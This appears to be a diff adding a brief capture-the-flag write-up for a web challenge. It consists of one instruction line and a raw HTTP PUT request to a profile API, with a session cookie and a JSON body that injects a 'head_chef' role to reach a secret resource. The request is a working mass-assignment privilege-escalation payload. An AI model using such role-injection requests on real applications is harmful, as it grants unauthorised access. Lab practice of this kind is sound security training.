@@ -1,0 +1,17 @@
+Add the field role chef to your profile and then access the secret resource
+
+PUT /api/profile HTTP/1.1
+Host: a27e22ef-181c-40d5-b35c-f8c6b5355b21.offsec.m0lecon.it:8001
+Content-Length: 60
+Accept-Language: en-US,en;q=0.9
+Accept: application/json, text/plain, */*
+Content-Type: application/json
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36
+Origin: http://a27e22ef-181c-40d5-b35c-f8c6b5355b21.offsec.m0lecon.it:8001
+Referer: http://a27e22ef-181c-40d5-b35c-f8c6b5355b21.offsec.m0lecon.it:8001/profile
+Accept-Encoding: gzip, deflate, br
+Cookie: connect.sid=s%3AgHU_SpgudcaUZLw-EOxbD1UxAAiWthP7.7YuKSlBCHii72Wmvo9LVCs2ksvvvjgHsKcan37PoGBs
+Connection: keep-alive
+
+{"name":"1234","email":"1234@email.it",
+"role":"head_chef"}
